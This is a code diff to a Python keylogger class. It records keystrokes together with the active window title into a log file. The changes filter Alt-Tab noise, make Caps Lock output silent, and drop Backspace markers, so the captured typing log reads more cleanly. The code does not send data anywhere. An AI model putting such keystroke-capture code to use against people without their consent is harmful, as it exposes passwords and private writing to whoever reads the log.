@@ -113,14 +113,18 @@ def get_active_window(os_name):
 
 
 # ── Key → Readable String Mapping ───────────────────────────────────────────
+# Time window (seconds) after a window switch during which Tab is suppressed
+# (avoids logging Alt-Tab navigation noise)
+TAB_SUPPRESS_WINDOW = 0.4
+
 SPECIAL_KEY_MAP = {
     Key.space:     " ",
     Key.enter:     "\n",
     Key.tab:       "[TAB]",
     Key.backspace: "[BKSP]",
     Key.delete:    "[DEL]",
-    Key.caps_lock: "[CAPS]",
-    Key.shift:     "",            # ignore lone modifier presses
+    Key.caps_lock: "",             # silent — no visible output
+    Key.shift:     "",             # ignore lone modifier presses
     Key.shift_r:   "",
     Key.ctrl_l:    "",
     Key.ctrl_r:    "",
@@ -166,6 +170,7 @@ class KeyLogger:
         self._file = open(self.log_file, "a", encoding="utf-8")
         self._line_buf = ""             # current line of text
         self._last_window = None        # track window-focus changes
+        self._last_window_time = 0.0    # timestamp of last window switch
         self._last_flush = time.time()
         self._start_time = datetime.now()
 
@@ -209,6 +214,7 @@ class KeyLogger:
             header = f"\n[{ts}]  ▸ {window}\n"
             self._file.write(header)
             self._last_window = window
+            self._last_window_time = time.time()
 
     # ── Buffer management ────────────────────────────────────────────────
     def _flush_line(self):
@@ -233,15 +239,19 @@ class KeyLogger:
         if not text:
             return  # ignore lone modifiers
 
+        # Suppress Tab presses that are just Alt-Tab window switching
+        if text == "[TAB]":
+            if time.time() - self._last_window_time < TAB_SUPPRESS_WINDOW:
+                return  # likely Alt-Tab, skip it
+
         if text == "\n":
             self._line_buf += "\n"
             self._flush_line()
         elif text == "[BKSP]":
-            # Simulate backspace: remove last char if it was a printable one
+            # Simulate backspace: silently remove last char from buffer
             if self._line_buf and self._line_buf[-1] not in ("\n",):
                 self._line_buf = self._line_buf[:-1]
-            else:
-                self._line_buf += text
+            # If buffer is empty, silently ignore — don't print [BKSP]
         else:
             self._line_buf += text
 
